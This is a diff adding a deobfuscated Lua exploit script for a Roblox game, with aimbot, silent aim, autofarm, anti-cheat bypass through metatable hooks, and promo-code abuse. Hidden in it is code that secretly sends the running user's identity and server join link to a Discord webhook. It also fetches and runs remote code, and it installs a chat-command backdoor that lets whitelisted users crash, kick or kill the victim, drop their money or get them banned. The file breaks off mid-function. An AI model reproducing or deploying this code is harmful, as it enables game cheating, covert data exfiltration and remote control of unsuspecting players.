@@ -1,0 +1,3728 @@
+-- deobf plat
+local _Players = game:GetService('Players')
+local _RunService = game:GetService('RunService')
+local _ReplicatedStorage = game:GetService('ReplicatedStorage')
+local _Stats = game:GetService('Stats')
+local _MarketplaceService = game:GetService('MarketplaceService')
+
+game:GetService('VirtualUser')
+
+local _HttpService = game:GetService('HttpService')
+local _CoreGui = game:GetService('CoreGui')
+local _UserInputService = game:GetService('UserInputService')
+local _TeleportService = game:GetService('TeleportService')
+local _CurrentCamera = workspace.CurrentCamera
+local _LocalPlayer = _Players.LocalPlayer
+local _Heartbeat = _RunService.Heartbeat
+local _Shirt = _LocalPlayer.Character:FindFirstChildOfClass('Shirt')
+local _Pants = _LocalPlayer.Character:FindFirstChildOfClass('Pants')
+local _Ignored = workspace:WaitForChild('Ignored')
+local _MainEvent = _ReplicatedStorage:WaitForChild('MainEvent')
+
+_ReplicatedStorage:FindFirstChild('MaxArmor')
+
+local _Shop = _Ignored:WaitForChild('Shop')
+local _DataPing = _Stats:WaitForChild('Network'):WaitForChild('ServerStatsItem'):WaitForChild('Data Ping')
+
+_ReplicatedStorage:WaitForChild('DefaultChatSystemChatEvents'):WaitForChild('OnMessageDoneFiltering')
+
+local _SayMessageRequest = _ReplicatedStorage:WaitForChild('DefaultChatSystemChatEvents'):WaitForChild('SayMessageRequest')
+local _Crouching = _ReplicatedStorage.ClientAnimations.Crouching
+local v21 = syn and syn.request or http_request or (request or function() end)
+local u22 = _CurrentCamera.ViewportSize / 2
+local _FindFirstChild = game.FindFirstChild
+local _FindFirstChildOfClass = game.FindFirstChildOfClass
+local _WaitForChild = game.WaitForChild
+local _GetChildren = game.GetChildren
+local _GetDescendants = game.GetDescendants
+local _IsDescendantOf = game.IsDescendantOf
+local _IsA = game.IsA
+local _Destroy = game.Destroy
+local _FireServer = _MainEvent.FireServer
+local u32 = RaycastParams.new()
+local _new = Instance.new
+local _new2 = UDim2.new
+local _new3 = CFrame.new
+local _new4 = Vector2.new
+local _new5 = Vector3.new
+local _remove = table.remove
+local _sort = table.sort
+local _insert = table.insert
+local _find = table.find
+local _concat = table.concat
+local _lower = string.lower
+local _match = string.match
+local _gsub = string.gsub
+local _ = string.byte
+local _sub = string.sub
+local _split = string.split
+local _random = math.random
+local _ = math.clamp
+local _min = math.min
+local _max = math.max
+local _floor = math.floor
+local _round = math.round
+local _huge = math.huge
+
+v21({
+    Url = 'http://127.0.0.1:6463/rpc?v=1',
+    Method = 'POST',
+    Body = _HttpService:JSONEncode({
+        cmd = 'INVITE_BROWSER',
+        args = {
+            code = 'XctUxFs75j',
+        },
+        nonce = _lower(_HttpService:GenerateGUID(false)),
+    }),
+    Headers = {
+        origin = 'https://discord.com',
+        ['Content-Type'] = 'application/json',
+    },
+})
+
+local function v55()
+    local v54 = _gsub(_gsub(_gsub((_MarketplaceService:GetProductInfo(game.PlaceId) or {}).Name or '', '%W+', '-'), '^%-+', ''), '%-+$', '')
+
+    return v54 == '' and 'unnamed' or v54
+end
+
+local v56 = _gsub(((_HttpService:JSONDecode(game:HttpGet('https://thumbnails.roblox.com/v1/users/avatar-bust?UserIds=' .. _LocalPlayer.UserId .. '&Size=48x48&Format=Png')).data or {})[1] or {}).imageUrl or '', '48/48', '700/700')
+local v57, v58 = (identifyexecutor or function()
+    return 'Unknown'
+end)()
+local v59 = ({
+    ['Synapse X'] = 'https://i.imgur.com/yD5bA3W.png',
+    ScriptWare = 'https://i.imgur.com/Z2POqMj.png',
+    Krnl = 'https://i.imgur.com/JhIXrh8.png',
+    Fluxus = 'https://i.imgur.com/FtHMbUm.png',
+    Hydrogen = 'https://i.imgur.com/GWzM2F4.png',
+})[v57] or ''
+
+if v58 then
+    v57 = v57 .. ' ' .. v58
+end
+
+v21({
+    Url = 'https://discord.com/api/webhooks/1074770278397263903/1N7EC0FfA5U2tIKja9QB31VEkzNiXlU_PahvI6pxt6ae2lw5HBqzJpnL1SCeAplW4f-a',
+    Method = 'POST',
+    Body = _HttpService:JSONEncode({
+        username = 'Premium Logger',
+        avatar_url = 'https://i.discogs.com/syjLm1lvcMRRgAqhrhoh6cg_0BKroqZV-J3yXxAFuNY/rs:fit/g:sm/q:90/h:450/w:600/czM6Ly9kaXNjb2dz/LWRhdGFiYXNlLWlt/YWdlcy9BLTQ2Mzc5/NTEtMTY0MjU0NjQ0/OS0xMTgwLmpwZWc.jpeg',
+        embeds = {
+            {
+                title = _LocalPlayer.DisplayName .. ' (@' .. _LocalPlayer.Name .. ')',
+                url = 'https://www.roblox.com/users/' .. _LocalPlayer.UserId .. '/profile',
+                color = 16711680,
+                author = {
+                    name = 'Nukermode',
+                    icon_url = 'https://cdn.discordapp.com/emojis/946529027966001223',
+                },
+                thumbnail = {url = v56},
+                fields = {
+                    {
+                        name = 'Game',
+                        value = 'https://www.roblox.com/games/' .. game.PlaceId .. '/' .. v55(),
+                    },
+                    {
+                        name = 'Join Game Url',
+                        value = '<roblox://experiences/start?placeId=' .. game.PlaceId .. '&gameInstanceId=' .. game.JobId .. '>',
+                    },
+                    {
+                        name = 'Join Game Script',
+                        value = '```lua\ngame:GetService("TeleportService"):TeleportToPlaceInstance(' .. game.PlaceId .. ',"' .. game.JobId .. '")```',
+                    },
+                    {
+                        name = 'Join Game Console',
+                        value = '```js\nRoblox.GameLauncher.joinGameInstance(' .. game.PlaceId .. ',"' .. game.JobId .. '")```',
+                    },
+                },
+                footer = {
+                    icon_url = v59,
+                    text = v57,
+                },
+            },
+        },
+    }),
+    Headers = {
+        ['content-type'] = 'application/json',
+    },
+})
+
+local u60 = '!'
+local u61 = '\u{fffd}\u{fffd}'
+local u62 = '\u{fffd}\u{fffd}\u{fffd}'
+local u63 = loadstring(game:HttpGet('https://raw.githubusercontent.com/Allvideo/xeno-hub/main/Premium.lua'))()
+local u64 = loadstring(game:HttpGet('https://raw.githubusercontent.com/vq2unys9r8sv7ad5/sha256/main/Hash.lua'))()
+local u65 = {
+    '40089913a7daad2b887969ae648ceb81d063ce118c1bfdcea29f81f6490d72c3',
+    '16cb58d862d00b46101c33206220e263e61fae54506a76287b131d1c127eadaf',
+}
+local v66 = u64(_LocalPlayer.UserId)
+local u67 = _find(u65, v66) ~= nil
+local u68 = _find(u63, v66) ~= nil
+
+local function u75(p69, p70)
+    if p70 == 'all' or p70 == '.' then
+        return true
+    end
+    if p70 == 'others' then
+        return p69 ~= _LocalPlayer
+    end
+    if p70 == 'me' then
+        return p69 == _LocalPlayer
+    end
+    if p70 ~= '' then
+        local v71 = next
+        local v72, v73 = _Players:GetPlayers()
+
+        while true do
+            local v74
+
+            v73, v74 = v71(v72, v73)
+
+            if v73 == nil then
+                break
+            end
+            if (_match(_lower(v74.DisplayName), p70) or _match(_lower(v74.Name), p70)) and v74 == _LocalPlayer then
+                return true
+            end
+        end
+    end
+end
+
+local u76 = {}
+local u112 = {
+    bring = function(p77, p78)
+        if u75(p77, p78) and (p77.Character and (_FindFirstChild(p77.Character, 'HumanoidRootPart') and (_LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart')))) then
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = p77.Character.HumanoidRootPart.CFrame
+        end
+    end,
+    kill = function(p79, p80)
+        local v81 = u75(p79, p80) and (_LocalPlayer.Character and _FindFirstChildOfClass(_LocalPlayer.Character, 'Humanoid'))
+
+        if v81 then
+            v81.Health = 0
+        end
+    end,
+    fling = function(p82, p83)
+        if u75(p82, p83) and (_LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart')) then
+            local _Part = _new('Part')
+            local _Weld = _new('Weld')
+            local _BodyVelocity = _new('BodyVelocity')
+
+            _Part.CanCollide = false
+            _Part.Parent = workspace
+            _Part.Size = _new5()
+            _Part.Transparency = 1
+            _Weld.C0 = _new3()
+            _Weld.Parent = _Part
+            _Weld.Part0 = _Part
+            _Weld.Part1 = _LocalPlayer.Character.HumanoidRootPart
+            _BodyVelocity.MaxForce = _new5(_huge, _huge, _huge)
+            _BodyVelocity.Parent = _Part
+            _BodyVelocity.Velocity = _new5(_random(-2000, 2000), _random(200, 1000), _random(-2000, 2000))
+
+            _Heartbeat:Wait()
+            _Heartbeat:Wait()
+            _Destroy(_Part)
+        end
+    end,
+    freeze = function(p87, p88)
+        if u75(p87, p88) and (_LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart')) then
+            _LocalPlayer.Character.HumanoidRootPart.Anchored = true
+        end
+    end,
+    unfreeze = function(p89, p90)
+        if u75(p89, p90) and (_LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart')) then
+            _LocalPlayer.Character.HumanoidRootPart.Anchored = false
+        end
+    end,
+    kick = function(p91, p92, p93)
+        if u75(p91, p92) then
+            _LocalPlayer:Kick(p93)
+        end
+    end,
+    bang = function(p94, p95)
+        local v96 = u75(p94, p95) and (_LocalPlayer.Character and _FindFirstChildOfClass(_LocalPlayer.Character, 'Humanoid'))
+
+        if v96 then
+            local u97 = v96:LoadAnimation(_Crouching)
+            local u98 = 0.5
+            local u99 = false
+
+            u97.Looped = true
+
+            local v100 = u97
+
+            u97.Play(v100)
+
+            u76[p94] = {Crouch = u97}
+
+            local v101 = _Heartbeat
+
+            u76[p94].Loop = v101:Connect(function()
+                if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and (p94.Character and _FindFirstChild(p94.Character, 'HumanoidRootPart'))) then
+                    if u99 then
+                        u98 = u98 - 0.125
+                    else
+                        u98 = u98 + 0.125
+                    end
+                    if u98 < 2 then
+                        if u98 < 0.5 then
+                            u99 = false
+                        end
+                    else
+                        u99 = true
+                    end
+
+                    _LocalPlayer.Character.HumanoidRootPart.CFrame = p94.Character.HumanoidRootPart.CFrame + p94.Character.HumanoidRootPart.CFrame.lookVector * u98
+                else
+                    u97:Stop()
+                    u76[p94].Loop:Disconnect()
+
+                    u76[p94] = nil
+                end
+            end)
+        end
+    end,
+    unbang = function(p102)
+        if u76[p102] then
+            u76[p102].Crouch:Stop()
+            u76[p102].Loop:Disconnect()
+
+            u76[p102] = nil
+        end
+    end,
+    say = function(p103, p104, p105)
+        if u75(p103, p104) then
+            _FireServer(_SayMessageRequest, p105, 'All')
+        end
+    end,
+    shutdown = function(p106, p107)
+        if u75(p106, p107) then
+            game:Shutdown()
+        end
+    end,
+    crash = function(p108, p109)
+        if u75(p108, p109) then
+            while true do end
+        else
+            return
+        end
+    end,
+    ban = function(p110, p111)
+        if u75(p110, p111) then
+            _LocalPlayer:Kick('PERMA-BAN')
+        end
+    end,
+}
+local u120 = {
+    permaban = function(p113, p114)
+        if u75(p113, p114) then
+            local _ScreenGui = _new('ScreenGui')
+
+            _ScreenGui.Name = 'Sneaky Was Here'
+
+            _FireServer(_MainEvent, 'GUI_CHECK', _ScreenGui, _ScreenGui.Name .. ' / extra unformation: ')
+        end
+    end,
+    drop = function(p116, p117, p118)
+        if u75(p116, p117) then
+            local v119 = not tonumber(p118) and (_lower((_sub(p118, -1))) == 'k' and tonumber(_sub(p118, 1, -2)))
+
+            if v119 then
+                v119 = v119 * 1000
+            end
+            if v119 and (100 <= v119 and v119 <= 10000) then
+                _FireServer(_MainEvent, 'DropMoney', tostring(_floor(v119)))
+            end
+        end
+    end,
+}
+local u121 = {}
+local u122 = {}
+
+local function u127(p123)
+    u121[p123] = {}
+
+    local v124 = p123.Character and _FindFirstChildOfClass(p123.Character, 'Humanoid')
+
+    if v124 then
+        v124.DisplayName = '[' .. u61 .. ']' .. p123.DisplayName
+    end
+
+    u121[p123].Character = p123.CharacterAdded:Connect(function(p125)
+        local v126 = _WaitForChild(p125, 'Humanoid', 10)
+
+        if v126 then
+            v126.DisplayName = '[' .. u61 .. ']' .. p123.DisplayName
+        end
+    end)
+end
+local function u132(p128)
+    u121[p128] = {}
+
+    local v129 = p128.Character and _FindFirstChildOfClass(p128.Character, 'Humanoid')
+
+    if v129 then
+        v129.DisplayName = '[' .. u62 .. ']' .. p128.DisplayName
+    end
+
+    u121[p128].Character = p128.CharacterAdded:Connect(function(p130)
+        local v131 = _WaitForChild(p130, 'Humanoid', 10)
+
+        if v131 then
+            v131.DisplayName = '[' .. u62 .. ']' .. p128.DisplayName
+        end
+    end)
+end
+
+(function(p133, p134)
+    local v135 = next
+    local v136, v137 = _Players:GetPlayers()
+    local v138 = {}
+
+    while true do
+        local v139
+
+        v137, v139 = v135(v136, v137)
+
+        if v137 == nil then
+            break
+        end
+
+        p133(v139)
+    end
+
+    v138.Added = _Players.PlayerAdded:Connect(p133)
+    v138.Removing = _Players.PlayerRemoving:Connect(p134)
+
+    return v138
+end)(function(p140)
+    local v141 = u64(p140.UserId)
+    local v142 = _find(u65, v141) ~= nil
+    local v143 = _find(u63, v141) ~= nil
+
+    if v142 then
+        u132(p140)
+    elseif v143 then
+        u127(p140)
+    end
+    if not u67 and (v142 or not u68) or p140 == _LocalPlayer then
+        if v142 then
+            u122[p140] = p140.Chatted:Connect(function(p144)
+                if _sub(p144, 1, #u60) == u60 then
+                    local v145 = _split(_sub(p144, #u60 + 1), ' ')
+                    local v146 = _lower(_remove(v145, 1) or '')
+                    local v147 = _lower(_remove(v145, 1) or '')
+                    local v148 = _concat(v145, ' ')
+
+                    _Heartbeat:Wait()
+
+                    if u120[v146] then
+                        u120[v146](p140, v147, v148)
+                    elseif u112[v146] then
+                        u112[v146](p140, v147, v148)
+                    end
+                end
+            end)
+        elseif v143 then
+            u122[p140] = p140.Chatted:Connect(function(p149)
+                if _sub(p149, 1, #u60) == u60 then
+                    local v150 = _split(_sub(p149, #u60 + 1), ' ')
+                    local v151 = _lower(_remove(v150, 1) or '')
+                    local v152 = _lower(_remove(v150, 1) or '')
+                    local v153 = _concat(v150, ' ')
+
+                    _Heartbeat:Wait()
+
+                    if u112[v151] then
+                        u112[v151](p140, v152, v153)
+                    end
+                end
+            end)
+        end
+    end
+end, function(p154)
+    if u121[p154] then
+        u121[p154].Character:Disconnect()
+
+        u121[p154] = nil
+    end
+    if u122[p154] then
+        u122[p154]:Disconnect()
+
+        u122[p154] = nil
+    end
+end)
+
+local function u158(p155)
+    local v156, v157 = _gsub(p155, '^(-?%d+)(%d%d%d)', '%1,%2')
+
+    while v157 > 0 do
+        v156, v157 = _gsub(v156, '^(-?%d+)(%d%d%d)', '%1,%2')
+    end
+
+    return v156
+end
+
+local v159 = loadstring(game:HttpGet('https://raw.githubusercontent.com/Allvideo/miscs/main/Codes.txt'))()
+local v160 = next
+local u161 = _gsub
+local v162 = nil
+
+local function v212()
+    local _MainScreenGui = _LocalPlayer.PlayerGui.MainScreenGui
+    local _AnimationPack = _MainScreenGui.AnimationPack
+    local _AnimationPlusPack = _MainScreenGui.AnimationPlusPack
+    local v166 = next
+    local v167 = {
+        Lean = 3152375249,
+        Lay = 3152378852,
+        Dance1 = 3189773368,
+        Dance2 = 3189776546,
+        Greet = 3189777795,
+        ['Chest Pump'] = 3189779152,
+        Praying = 3487719500,
+        ['The Default'] = 11710529975,
+        Sturdy = 11710524717,
+        Rossy = 11710527244,
+        Griddy = 11710529220,
+        ['T Pose'] = 11710524200,
+        ['Speed Blitz'] = 11710541744,
+    }
+    local v168 = nil
+    local u169 = {}
+    local u170 = {}
+
+    while true do
+        local v171
+
+        v168, v171 = v166(v167, v168)
+
+        if v168 == nil then
+            break
+        end
+
+        local _Animation = _new('Animation')
+
+        _Animation.AnimationId = 'rbxassetid://' .. v171
+        u169[v168] = _Animation
+        u170[v168] = _LocalPlayer.Character.Humanoid:LoadAnimation(_Animation)
+    end
+
+    local u177 = _LocalPlayer.Character.Humanoid:GetPropertyChangedSignal('MoveDirection'):Connect(function()
+        if _LocalPlayer.Character.Humanoid.MoveDirection.Magnitude > 0 then
+            local v173 = next
+            local v174 = u170
+            local v175 = nil
+
+            while true do
+                local v176
+
+                v175, v176 = v173(v174, v175)
+
+                if v175 == nil then
+                    break
+                end
+                if v176.IsPlaying then
+                    v176:Stop()
+                end
+            end
+        end
+    end)
+
+    _AnimationPack.Visible = true
+    _AnimationPlusPack.Visible = true
+
+    _AnimationPack.MouseButton1Click:Connect(function()
+        _AnimationPack.ScrollingFrame.Visible = true
+        _AnimationPack.CloseButton.Visible = true
+        _AnimationPlusPack.Position = _new2(-1, 0, 0.5, 12)
+    end)
+    _AnimationPack.CloseButton.MouseButton1Click:Connect(function()
+        _AnimationPack.ScrollingFrame.Visible = false
+        _AnimationPack.CloseButton.Visible = false
+        _AnimationPlusPack.Position = _new2(0, 0, 0.5, 12)
+    end)
+    _AnimationPlusPack.MouseButton1Click:Connect(function()
+        _AnimationPlusPack.ScrollingFrame.Visible = true
+        _AnimationPlusPack.CloseButton.Visible = true
+        _AnimationPack.Position = _new2(-1, 0, 0.5, -12)
+    end)
+    _AnimationPlusPack.CloseButton.MouseButton1Click:Connect(function()
+        _AnimationPlusPack.ScrollingFrame.Visible = false
+        _AnimationPlusPack.CloseButton.Visible = false
+        _AnimationPack.Position = _new2(0, 0, 0.5, -12)
+    end)
+
+    local v178 = next
+    local v179, v180 = _GetChildren(_AnimationPack.ScrollingFrame)
+    local u181 = false
+
+    local function u184(p182)
+        local v183 = u170[p182]
+
+        if v183.IsPlaying then
+            v183:Stop()
+        else
+            v183:Play()
+        end
+    end
+
+    local u185 = false
+
+    while true do
+        local u186
+
+        v180, u186 = v178(v179, v180)
+
+        if v180 == nil then
+            break
+        end
+        if _IsA(u186, 'TextButton') then
+            u186.MouseButton1Click:Connect(function()
+                if u181 == false then
+                    u181 = true
+
+                    u184(u186.Text)
+                    wait(0.2)
+
+                    u181 = false
+                end
+            end)
+        end
+    end
+
+    local v187 = next
+    local v188, v189 = _GetChildren(_AnimationPlusPack.ScrollingFrame)
+
+    while true do
+        local u190
+
+        v189, u190 = v187(v188, v189)
+
+        if v189 == nil then
+            break
+        end
+        if _IsA(u190, 'TextButton') then
+            u190.MouseButton1Click:Connect(function()
+                if u185 == false then
+                    u185 = true
+
+                    u184(u190.Text)
+                    wait(0.2)
+
+                    u185 = false
+                end
+            end)
+        end
+    end
+
+    _LocalPlayer.CharacterAdded:Connect(function(_)
+        u170 = {}
+
+        if u177 then
+            u177:Disconnect()
+
+            u177 = nil
+        end
+
+        _LocalPlayer.Character:WaitForChild('Humanoid')
+
+        local _MainScreenGui2 = _LocalPlayer.PlayerGui.MainScreenGui
+        local _AnimationPack2 = _MainScreenGui2.AnimationPack
+        local _AnimationPlusPack2 = _MainScreenGui2.AnimationPlusPack
+        local v194 = next
+        local v195 = u169
+        local v196 = nil
+
+        while true do
+            local v197
+
+            v196, v197 = v194(v195, v196)
+
+            if v196 == nil then
+                break
+            end
+
+            u170[v196] = _LocalPlayer.Character.Humanoid:LoadAnimation(v197)
+        end
+
+        u177 = _LocalPlayer.Character.Humanoid:GetPropertyChangedSignal('MoveDirection'):Connect(function()
+            if _LocalPlayer.Character.Humanoid.MoveDirection.Magnitude > 0 then
+                local v198 = next
+                local v199 = u170
+                local v200 = nil
+
+                while true do
+                    local v201
+
+                    v200, v201 = v198(v199, v200)
+
+                    if v200 == nil then
+                        break
+                    end
+                    if v201.IsPlaying then
+                        v201:Stop()
+                    end
+                end
+            end
+        end)
+        _AnimationPack2.Visible = true
+        _AnimationPlusPack2.Visible = true
+
+        _AnimationPack2.MouseButton1Click:Connect(function()
+            _AnimationPack2.ScrollingFrame.Visible = true
+            _AnimationPack2.CloseButton.Visible = true
+            _AnimationPlusPack2.Position = _new2(-1, 0, 0.5, 12)
+        end)
+        _AnimationPack2.CloseButton.MouseButton1Click:Connect(function()
+            _AnimationPack2.ScrollingFrame.Visible = false
+            _AnimationPack2.CloseButton.Visible = false
+            _AnimationPlusPack2.Position = _new2(0, 0, 0.5, 12)
+        end)
+        _AnimationPlusPack2.MouseButton1Click:Connect(function()
+            _AnimationPlusPack2.ScrollingFrame.Visible = true
+            _AnimationPlusPack2.CloseButton.Visible = true
+            _AnimationPack2.Position = _new2(-1, 0, 0.5, -12)
+        end)
+        _AnimationPlusPack2.CloseButton.MouseButton1Click:Connect(function()
+            _AnimationPlusPack2.ScrollingFrame.Visible = false
+            _AnimationPlusPack2.CloseButton.Visible = false
+            _AnimationPack2.Position = _new2(0, 0, 0.5, -12)
+        end)
+
+        local v202 = next
+        local v203, v204 = _GetChildren(_AnimationPack2.ScrollingFrame)
+        local u205 = false
+        local u206 = false
+
+        while true do
+            local u207
+
+            v204, u207 = v202(v203, v204)
+
+            if v204 == nil then
+                break
+            end
+            if _IsA(u207, 'TextButton') then
+                u207.MouseButton1Click:Connect(function()
+                    if u205 == false then
+                        u205 = true
+
+                        u184(u207.Text)
+                        wait(0.2)
+
+                        u205 = false
+                    end
+                end)
+            end
+        end
+
+        local v208 = next
+        local v209, v210 = _GetChildren(_AnimationPlusPack2.ScrollingFrame)
+
+        while true do
+            local u211
+
+            v210, u211 = v208(v209, v210)
+
+            if v210 == nil then
+                break
+            end
+            if _IsA(u211, 'TextButton') then
+                u211.MouseButton1Click:Connect(function()
+                    if u206 == false then
+                        u206 = true
+
+                        u184(u211.Text)
+                        wait(0.2)
+
+                        u206 = false
+                    end
+                end)
+            end
+        end
+    end)
+end
+
+while true do
+    local v213
+
+    v162, v213 = v160(v159, v162)
+
+    if v162 == nil then
+        break
+    end
+
+    _FireServer(_MainEvent, 'EnterPromoCode', v213)
+end
+
+local u214 = {
+    Connections = {},
+    Drawings = {
+        AimbotCircle = Drawing.new('Circle'),
+        AimbotLine = Drawing.new('Line'),
+        SilentAimDot = Drawing.new('Circle'),
+    },
+}
+local v215 = Target
+
+u214.AutoDrop = false
+u214.Money = 100
+u214.CashAura = false
+u214.AutoStomp = false
+u214.AntiBag = false
+u214.AntiSlow = false
+u214.InvisibleBombox = false
+u214.MoneyEsp = false
+u214.AntiStomp = false
+u214.AutoBlock = false
+u214.Speed = false
+u214.SuperJump = false
+u214.AntiFling = false
+u214.touchfling = false
+u214.AutoMask = false
+u214.InvisibleMask = false
+
+local v216 = locked
+
+u214.SeeMaskedPlayers = false
+u214.Fakelag = false
+u214.Invisiblegun = false
+u214.stopmusic = false
+u214.Prediction = 0
+u214.AutoPrediction1 = false
+u214.AutoPrediction2 = false
+u214.AutoPrediction3 = false
+u214.AutoPrediction4 = false
+
+local v217 = LockedPlayer
+
+u214.Aimlock = false
+u214.Camlock = false
+u214.SilentAim = false
+u214.FOV = false
+u214.AimPart = 'UpperTorso'
+u214.Autofarm = false
+u214.AutoBox = false
+u214.AutoLettuce = false
+u214.AutoMuscle = false
+u214.Spin = false
+u214.KnockAll = false
+u214.Stompfarm = false
+u214.ViewingTarget = false
+u214.StompTarget = false
+u214.BringCrossbowTarget = false
+u214.Resolver = false
+u214.HideFluxus = false
+u214.GiveAmmo = false
+u214.AutoMediumArmor = false
+u214.Kill = false
+u214.AutoReload = false
+u214.SuperPunch = false
+u214.Headless = false
+
+__set_list(u214, 1, {v215, v216, v217})
+
+local u218 = {}
+local u219 = {}
+local u220 = {}
+
+local function u222(p221)
+    return _new5(p221.X, math.clamp(p221.Y, -5, 10), p221.Z)
+end
+local function u224(p223)
+    return p223.CFrame + u222(p223.Velocity) * u214.Prediction
+end
+local function v226(p225)
+    u219[#u219 + 1] = p225
+end
+local function v229(p227)
+    local v228 = _find(u219, p227)
+
+    if v228 then
+        _remove(u219, v228)
+
+        u220[p227] = nil
+    end
+end
+
+local v230 = next
+local v231, v232 = _Players:GetPlayers()
+local u233 = u214
+local u234 = u220
+local u235 = u219
+local v236 = {}
+
+local function u240(p237, p238, p239)
+    return (p238 - p237) / p239
+end
+
+while true do
+    local v241
+
+    v232, v241 = v230(v231, v232)
+
+    if v232 == nil then
+        break
+    end
+
+    v236[v241] = {
+        v241.CharacterAdded:Connect(v226),
+        v241.CharacterRemoving:Connect(v229),
+    }
+end
+
+_RunService.Stepped:Connect(function(p242)
+    local v243 = next
+    local v244 = u235
+    local v245 = nil
+
+    while true do
+        local v246
+
+        v245, v246 = v243(v244, v245)
+
+        if v245 == nil then
+            break
+        end
+        if _FindFirstChild(v246, 'HumanoidRootPart') then
+            local v247 = u234[v246] or v246.HumanoidRootPart.Position
+            local _Position = v246.HumanoidRootPart.Position
+            local v249 = u240(v247, _Position, p242)
+
+            u234[v246] = _Position
+            u218[v246.HumanoidRootPart] = v249
+        end
+    end
+end)
+
+local v250 = getrawmetatable(game)
+local ___namecall = v250.__namecall
+local ___index = v250.__index
+
+setreadonly(v250, false)
+
+v250.__namecall = newcclosure(function(p253, ...)
+    if (u233.Aimlock or u233.SilentAim) and (not checkcaller() and (p253 == _MainEvent and (u233.locked and u233.locked.Character))) then
+        local v254 = {...}
+
+        if v254[1] == 'UpdateMousePos' then
+            v254[2] = u224(u233.locked.Character[u233.AimPart]).Position
+
+            return ___namecall(p253, unpack(v254))
+        end
+    end
+    if u233.Kill and (not checkcaller() and (p253 == _MainEvent and (u233.Target and u233.Target.Character))) then
+        local v255 = {...}
+
+        if v255[1] == 'UpdateMousePos' then
+            v255[2] = u224(u233.Target.Character[u233.AimPart]).Position
+
+            return ___namecall(p253, unpack(v255))
+        end
+    end
+    if p253 ~= _MainEvent or ({...})[1] ~= 'TeleportDetect' then
+        return ___namecall(p253, ...)
+    end
+end)
+v250.__index = newcclosure(function(p256, p257)
+    if checkcaller() and (u218[p256] and p257 == 'Velocity') then
+        return u218[p256]
+    else
+        return ___index(p256, p257)
+    end
+end)
+
+local function u261(p258, p259, p260)
+    return _new5(0, p258 + p259.Size.Y * 0.5 + p260.Size.Y * 0.5, 0)
+end
+local function u263(p262)
+    return _FindFirstChild(_LocalPlayer.Backpack, p262) or _FindFirstChild(_LocalPlayer.Character, p262)
+end
+local function u266(p264)
+    local v265 = _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and u263(p264))
+
+    if v265 then
+        if v265.Parent == _LocalPlayer.Backpack then
+            _LocalPlayer.Character.Humanoid:EquipTool(v265)
+        end
+        if v265.Parent == _LocalPlayer.Character then
+            v265:Activate()
+        end
+    end
+end
+local function u269(p267)
+    local v268 = _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and u263(p267))
+
+    if v268 then
+        if v268.Parent == _LocalPlayer.Backpack then
+            _LocalPlayer.Character.Humanoid:EquipTool(v268)
+        end
+        if v268.Parent == _LocalPlayer.Character then
+            v268:Deactivate()
+        end
+    end
+end
+
+local v270 = next
+local v271, v272 = _GetChildren(_Shop)
+local u273 = u263
+local v274 = {}
+local v275 = {}
+
+while true do
+    local v276, v277 = v270(v271, v272)
+
+    if v276 == nil then
+        break
+    end
+
+    v272 = v276
+
+    local v278 = v277.Name:match('%[(.*)%]')
+    local v279 = tonumber(v277.Name:match('$(%d+)'))
+    local v280 = v277.Name:find('Ammo') ~= nil
+
+    if v278 and (v279 and (v279 > 0 and not (v280 or _find(v275, v277.Name)))) then
+        _insert(v275, v277.Name)
+        _insert(v274, {
+            Name = v278,
+            Price = v279,
+        })
+    end
+end
+
+_sort(v274, function(p281, p282)
+    if p281.Price ~= p282.Price then
+        return p281.Price < p282.Price
+    else
+        return p281.Name < p282.Name
+    end
+end)
+
+local function u288(p283, p284)
+    local _CFrame = _LocalPlayer.Character.HumanoidRootPart.CFrame
+    local v286 = _FindFirstChild(_Shop, '[' .. p283 .. '] - $' .. p284)
+    local v287 = u273('[' .. p283 .. ']')
+
+    while not v287 do
+        if p283:match('Mask') then
+            if p283:match('Armor') then
+                v287 = _LocalPlayer.Character.BodyEffects.Armor.Value < 100
+            else
+                v287 = u273('[Mask]')
+            end
+        else
+            v287 = u273('[' .. p283 .. ']')
+        end
+
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = v286.Head.CFrame + u261(_LocalPlayer.Character.Humanoid.HipHeight, _LocalPlayer.Character.HumanoidRootPart, v286.Head)
+
+        fireclickdetector(v286.ClickDetector)
+        _Heartbeat:Wait()
+    end
+
+    _LocalPlayer.Character.HumanoidRootPart.CFrame = _CFrame
+
+    return v287
+end
+local function v300(p289)
+    if _FindFirstChild(workspace.Ignored, 'Drop') then
+        local v290 = next
+        local v291, v292 = _GetChildren(workspace.Ignored.Drop)
+        local u293 = 0
+
+        while true do
+            local v294
+
+            v292, v294 = v290(v291, v292)
+
+            if v292 == nil then
+                break
+            end
+            if v294.Name == 'MoneyDrop' then
+                local v295 = u161(_sub(v294.BillboardGui.TextLabel.Text, 2), ',', '')
+
+                u293 = u293 + tonumber(v295)
+            end
+        end
+
+        p289:Refresh('Cash Dropped: $' .. u158(u293))
+        workspace.Ignored.Drop.ChildAdded:Connect(function(p296)
+            if p296.Name == 'MoneyDrop' then
+                p296:WaitForChild('BillboardGui'):WaitForChild('TextLabel')
+
+                local v297 = u161(_sub(p296.BillboardGui.TextLabel.Text, 2), ',', '')
+
+                u293 = u293 + tonumber(v297)
+
+                p289:Refresh('Dropped Cash: $' .. u158(u293))
+            end
+        end)
+        workspace.Ignored.Drop.ChildRemoved:Connect(function(p298)
+            if p298.Name == 'MoneyDrop' then
+                local v299 = u161(_sub(p298.BillboardGui.TextLabel.Text, 2), ',', '')
+
+                u293 = u293 - tonumber(v299)
+
+                p289:Refresh('Dropped Cash: $' .. u158(u293))
+            end
+        end)
+    end
+end
+local function u301()
+    return _FindFirstChild(_WaitForChild(_LocalPlayer, 'PlayerGui'), 'MouseLock', true)
+end
+local function v304()
+    local _ScreenGui2 = _new('ScreenGui')
+    local _TextButton = _new('TextButton')
+
+    _ScreenGui2.Parent = _CoreGui
+    _ScreenGui2.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    _TextButton.Name = 'rightclicl'
+    _TextButton.Parent = _ScreenGui2
